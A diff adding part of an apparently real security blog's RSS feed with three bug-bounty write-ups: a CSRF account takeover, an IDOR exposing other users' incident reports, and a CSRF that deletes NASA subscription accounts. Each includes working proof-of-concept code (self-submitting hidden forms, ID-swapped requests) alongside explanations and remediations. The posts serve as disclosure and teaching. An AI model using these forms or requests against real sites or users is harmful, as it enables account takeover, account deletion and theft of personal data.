+<span class="language-freedesktop"><span class="hljs-attr">name</span><span class="hljs-operator">=</span>Changed+name&amp;gender<span class="hljs-operator">=</span>other&amp;dni<span class="hljs-operator">=</span>00000000A&amp;email<span class="hljs-operator">=</span>attacker%40attacker.example</span>
+</code></pre>
+</div><h3 id="2-self-submitting-malicious-form"><a class="heading-anchor" href="#2-self-submitting-malicious-form" aria-hidden="true" tabindex="-1">#</a>2. Self-submitting malicious form</h3>
+<p>The whole attack fits in an HTML page served from any domain. The form mirrors the profile fields, targets the vulnerable controller and submits itself on load:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">id</span>=<span class="hljs-string">&quot;csrf&quot;</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;https://***.com/wp-content/plugins/gaportal/public/controller.php&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;name&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;Changed name&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;gender&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;other&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;dni&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;00000000A&quot;</span>&gt;</span>
+  <span class="hljs-tag">&lt;<span class="hljs-name">input</span> <span class="hljs-attr">type</span>=<span class="hljs-string">&quot;hidden&quot;</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;email&quot;</span> <span class="hljs-attr">value</span>=<span class="hljs-string">&quot;attacker@attacker.example&quot;</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+  <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">&quot;csrf&quot;</span>).<span class="hljs-title function_">submit</span>();
+</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre>
+</div><h3 id="3-from-forged-request-to-takeover"><a class="heading-anchor" href="#3-from-forged-request-to-takeover" aria-hidden="true" tabindex="-1">#</a>3. From forged request to takeover</h3>
+<ol>
+<li>The victim, with an active session on <code>***.com</code>, visits the attacker&#39;s page.</li>
+<li>The browser sends the <code>POST</code> to the legitimate controller together with the session cookie.</li>
+<li>The server processes the request without checking where it came from and updates the email.</li>
+<li>The attacker requests a password reset: the link lands in their inbox.</li>
+<li>They set a new password and access the victim&#39;s account.</li>
+</ol>
+<p>During validation, a test mailbox on a domain we control was used, and only the session change on the lab account was verified.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>There was no CSRF token bound to the session and no double-submit validation.</li>
+<li>The backend did not check <code>Origin</code>, <code>Referer</code> or <code>Sec-Fetch-Site</code>.</li>
+<li>Changing an email is a critical action, but it was treated like any other profile edit: no current password and no confirmation to the previous address.</li>
+<li>The reset flow trusted whatever email was stored at that moment.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Unauthorized modification of personal data (name, gender, ID number and email).</li>
+<li>Change of the account email without the owner&#39;s consent.</li>
+<li>Full account compromise (Account Takeover) through the password reset flow.</li>
+<li>Loss of control for the legitimate user and possible access to sensitive information stored in the account.</li>
+</ul>
+<p>Rating: <strong>Medium</strong> (CVSS 4.0 · 6.4). The attack requires victim interaction (<code>UI:A</code>), but the impact on the account and on downstream systems is high.</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Mandatory CSRF token:</strong> unique, unpredictable and bound to the session; validated server-side on every sensitive request.</li>
+<li><strong>Header validation:</strong> check <code>Origin</code> and <code>Referer</code> (or <code>Sec-Fetch-Site</code>) against the legitimate domain.</li>
+<li><strong>Re-authentication:</strong> require the current password before changing critical data, especially the email.</li>
+<li><strong>Two-step confirmation:</strong> send a confirmation link to the original email and notify the previous address about the change.</li>
+<li><strong>Defense in depth:</strong> MFA for critical actions and session cookies with <code>SameSite=Lax</code> or <code>Strict</code>.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>A CSRF is not measured by what it lets you do, but by the most dangerous field it lets you touch. On &quot;change the name&quot; it is noise; on &quot;change the email&quot; it is a takeover. When reviewing any authenticated form, the right question is always what the worst possible action with that request is and which controls surround it.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>IDOR in incidents: read other users&#39; incidents and photos by changing the ID</title>
+      <link>https://wbossw.github.io/en/posts/idor-incidencias-otros-usuarios/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/idor-incidencias-otros-usuarios/</guid>
+      <pubDate>Fri, 27 Mar 2026 00:00:00 GMT</pubDate>
+      
+      <description>The incident detail endpoint only checked that a session existed. With numeric, sequential identifiers, any user could enumerate other people&#39;s incidents and see names, descriptions and attached photos.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>IDOR</category>
+      <category>Broken Access Control</category>
+      <category>Enumeration</category>
+      <category>Bug Bounty</category>
+      <dc:subject>High · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The application lets users file incidents with a description, photos and contact details. Each incident has its own URL with a numeric, sequential identifier.</p>
+<p>The backend verified that the user was authenticated, but not that the incident belonged to them. Changing the number in the URL was enough to read another person&#39;s full incident: name, profile picture, description, attached images and contextual report data.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> civic app for reporting and tracking incidents.</li>
+<li><strong>Endpoint:</strong> <code>/incidents/{id}</code> (incident detail).</li>
+<li><strong>Authentication:</strong> basic user account; no special role required.</li>
+<li><strong>Scope:</strong> own test accounts and incidents; only the identifiers strictly necessary to demonstrate the flaw were queried.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>Creating a test incident redirects the app to a URL like this:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17492</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;session&gt;
+</code></pre>
+</div><p>The identifier is a sequential integer. Changing the last digit to the previous incident&#39;s ID did not return a permission error: it returned the full detail of someone else&#39;s incident. The response included the user&#39;s name, profile picture, problem description, attached images and report metadata.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-create-an-account-and-your-own-incident"><a class="heading-anchor" href="#1-create-an-account-and-your-own-incident" aria-hidden="true" tabindex="-1">#</a>1. Create an account and your own incident</h3>
+<p>Register on the platform, sign in and create a test incident. Note the assigned identifier:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17492</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;session&gt;
+</code></pre>
+</div><h3 id="2-change-the-identifier"><a class="heading-anchor" href="#2-change-the-identifier" aria-hidden="true" tabindex="-1">#</a>2. Change the identifier</h3>
+<p>Replace the identifier with another incident&#39;s, for example the previous one:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/incidents/17491</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>app.***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;session&gt;
+</code></pre>
+</div><h3 id="3-observe-the-response"><a class="heading-anchor" href="#3-observe-the-response" aria-hidden="true" tabindex="-1">#</a>3. Observe the response</h3>
+<p>The server returns <code>200 OK</code> with another user&#39;s incident: name, profile picture, description, attached images and contextual information. There is no ownership or permission check.</p>
+<h3 id="4-confirm-enumeration"><a class="heading-anchor" href="#4-confirm-enumeration" aria-hidden="true" tabindex="-1">#</a>4. Confirm enumeration</h3>
+<p>Repeat the process with several consecutive identifiers to confirm that access is not a coincidence, but that any authenticated account can walk through the entire list.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>The backend checked authentication, but not object-level authorization.</li>
+<li>The identifier was numeric and sequential, turning a single flaw into mass enumeration.</li>
+<li>The interface only showed your own incidents, but the endpoint answered to any valid identifier.</li>
+<li>There was no rate limiting or detection of enumeration patterns.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Unauthorized access to other users&#39; sensitive information.</li>
+<li>Exposure of the name, profile picture, description and attached images of every incident.</li>
+<li>Mass collection of personal data through enumeration.</li>
+<li>Potential non-compliance with data protection regulations (GDPR).</li>
+<li>A foundation for social engineering attacks using real victim information.</li>
+<li>High confidentiality impact; no data was modified or deleted.</li>
+</ul>
+<p>Rating: <strong>High</strong> (CVSS 4.0 · 8.7).</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Object-level authorization:</strong> verify on every request that the authenticated user owns the incident or has explicit permissions.</li>
+<li><strong>Backend validation:</strong> do not rely on the interface only showing your own incidents.</li>
+<li><strong>Unpredictable identifiers:</strong> replace sequential IDs with UUIDs or other random identifiers.</li>
+<li><strong>Limit enumeration:</strong> detect suspicious patterns and apply per-user rate limiting.</li>
+<li><strong>Controlled responses:</strong> return generic <code>403</code> or <code>404</code> responses when unauthorized, without leaking whether the resource exists.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>An IDOR does not need anything sophisticated: it is often just a number you can change by hand. What makes the difference is the data exposed. Here it was not just an internal identifier, but photos, descriptions and personal data of third parties. If the identifier is sequential and the object holds sensitive information, enumeration is a matter of minutes.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>CSRF in NASA Subscription Service: deleting a victim&#39;s account without consent</title>
+      <link>https://wbossw.github.io/en/posts/csrf-nasa-subscription-service-borrado-cuenta/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/csrf-nasa-subscription-service-borrado-cuenta/</guid>
+      <pubDate>Fri, 27 Feb 2026 00:00:00 GMT</pubDate>
+      
+      <description>NASA&#39;s subscription service had no CSRF token and did not ask for the password when processing an unsubscribe request. While the victim was logged in, visiting a malicious page was enough to permanently delete their account.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>CSRF</category>
+      <category>Web</category>
+      <category>Bug Bounty</category>
+      <category>OWASP</category>
+      <dc:subject>Low · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The NASA Subscription Service (<code>pds.nasa.gov</code>) lets users manage their subscription and unsubscribe from the account. The unsubscribe action was sent as a <code>POST</code> request authenticated only by the session cookie, with no CSRF token, no origin validation and no password or additional confirmation.</p>
+<p>As a result, an attacker could build a page with a hidden form targeting the unsubscribe endpoint. If an authenticated victim visited that page, the browser sent the request with the victim&#39;s own session and the account was permanently deleted without their consent.</p>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>The subscription cancellation flow completed with a <code>POST</code> request to <code>/datasearch/subscription-service/nu_unsubscribe_response.cfm</code>. Intercepting the request showed three things:</p>
+<ol>
+<li>There was no hidden CSRF token field or session-bound anti-CSRF header.</li>
+<li>The server did not reject the request when the <code>Origin</code> and <code>Referer</code> headers were missing.</li>
+<li>The current password and any explicit confirmation were skipped before executing an irreversible destructive action.</li>
+</ol>
+<p>The endpoint trusted only the session cookie, which the browser sends automatically on any request to the domain. Under those conditions, a form hosted on another domain could reproduce the entire unsubscribe action.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-build-the-malicious-page"><a class="heading-anchor" href="#1-build-the-malicious-page" aria-hidden="true" tabindex="-1">#</a>1. Build the malicious page</h3>
+<p>Create an HTML document with a hidden form pointing at the unsubscribe endpoint that submits itself with JavaScript as soon as the page loads:</p>
+<div class="code-block" data-lang="html">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">html</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-html"><span class="hljs-meta">&lt;!DOCTYPE <span class="hljs-keyword">html</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">html</span> <span class="hljs-attr">lang</span>=<span class="hljs-string">&quot;es&quot;</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">head</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">charset</span>=<span class="hljs-string">&quot;UTF-8&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">meta</span> <span class="hljs-attr">name</span>=<span class="hljs-string">&quot;viewport&quot;</span> <span class="hljs-attr">content</span>=<span class="hljs-string">&quot;width=device-width, initial-scale=1.0&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">title</span>&gt;</span>PoC CSRF - NASA - wbossw<span class="hljs-tag">&lt;/<span class="hljs-name">title</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">head</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">body</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">h1</span>&gt;</span>CSRF PoC - NASA - wbossw<span class="hljs-tag">&lt;/<span class="hljs-name">h1</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">form</span> <span class="hljs-attr">action</span>=<span class="hljs-string">&quot;https://pds.nasa.gov/datasearch/subscription-service/nu_unsubscribe_response.cfm&quot;</span> <span class="hljs-attr">method</span>=<span class="hljs-string">&quot;POST&quot;</span> <span class="hljs-attr">id</span>=<span class="hljs-string">&quot;csrfForm&quot;</span>&gt;</span>
+    <span class="hljs-tag">&lt;/<span class="hljs-name">form</span>&gt;</span>
+    <span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">
+        <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">&#x27;csrfForm&#x27;</span>).<span class="hljs-title function_">submit</span>();
+    </span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">body</span>&gt;</span>
+<span class="hljs-tag">&lt;/<span class="hljs-name">html</span>&gt;</span>
+</code></pre>
+</div><h3 id="2-visit-the-page-while-signed-in"><a class="heading-anchor" href="#2-visit-the-page-while-signed-in" aria-hidden="true" tabindex="-1">#</a>2. Visit the page while signed in</h3>
+<p>The victim must have an open session on <code>pds.nasa.gov</code> and visit the page while still authenticated. As soon as the document loads, the form submits on its own; no click or extra interaction is needed.</p>
+<h3 id="3-observe-the-result"><a class="heading-anchor" href="#3-observe-the-result" aria-hidden="true" tabindex="-1">#</a>3. Observe the result</h3>
+<p>The browser automatically attaches the session cookie to the <code>POST</code> request. The server processes the cancellation and the account is permanently deleted.</p>
+<p><strong>Expected behaviour:</strong> reject the request if it does not include a valid CSRF token, if the origin is not legitimate, or if the user has not confirmed the action with their password or through an additional step.</p>
+<p><strong>Actual behaviour:</strong> the request is accepted with the session cookie alone, so any external site can trigger account deletion.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li><strong>No CSRF token:</strong> the cancellation was not tied to an unpredictable, session-bound token.</li>
+<li><strong>No origin validation:</strong> the server did not check <code>Origin</code>, <code>Referer</code> or any other contextual signal.</li>
+<li><strong>No re-authentication:</strong> a destructive, irreversible action ran with the passive session, without asking for the password or explicit confirmation.</li>
+<li><strong>Session cookie sent automatically:</strong> because it was a cross-site form <code>POST</code>, the browser attached the <code>pds.nasa.gov</code> cookie even though the malicious page lived on another domain.</li>
+<li><strong>Permanent action:</strong> cancellation required no email follow-up or grace period that would let the user recover the account.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li><strong>Permanent loss of the account</strong> and of any associated subscriptions or preferences.</li>
+<li><strong>User-level denial of service:</strong> the victim loses access without having taken any conscious action.</li>
+<li><strong>Manipulation of sensitive actions:</strong> an apparently harmless link or page can execute a destructive operation on the user&#39;s behalf.</li>
+<li><strong>Minimal interaction required:</strong> the victim only needs to be authenticated and visit the malicious page.</li>
+<li><strong>Confidentiality and integrity of the rest of the platform:</strong> no data was exposed and no other resources were modified.</li>
+</ul>
+<p>The program rated the finding as <strong>Low (P4)</strong>, with no CVSS score assigned.</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Per-session CSRF token:</strong> include an unpredictable token in the unsubscribe form and validate it on the server before processing the request.</li>
+<li><strong><code>SameSite</code> cookies:</strong> set the session cookie to <code>SameSite=Lax</code> or <code>SameSite=Strict</code> as defence in depth; <code>Lax</code> blocks it on cross-site <code>POST</code> requests.</li>
+<li><strong>Validate <code>Origin</code> and <code>Referer</code>:</strong> reject requests whose origin is not the application&#39;s legitimate domain.</li>
+<li><strong>Re-authenticate destructive actions:</strong> ask for the current password or an explicit confirmation before deleting the account.</li>
+<li><strong>Out-of-band confirmation:</strong> send an email with a signed, short-lived link to complete the cancellation, with a grace period if the design allows it.</li>
+<li><strong>Logging and alerts:</strong> audit account deletions and notify the user by email when the process starts or completes.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>CSRF on a destructive action is especially dangerous because it does not need to steal credentials: it only needs the victim&#39;s session to still be open. Protection should combine an anti-CSRF token, <code>SameSite</code> cookies, origin validation and, for irreversible operations such as account deletion, an explicit confirmation or re-authentication. If cancellation can be triggered by a simple automatic form, any page visited by a signed-in user becomes a self-destruct button.</p>
+<blockquote>
+<p>&quot;I am proud to be able to say the following sentence. I have found a security flaw at NASA, we will see you soon wbossw.&quot;</p>
+</blockquote>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
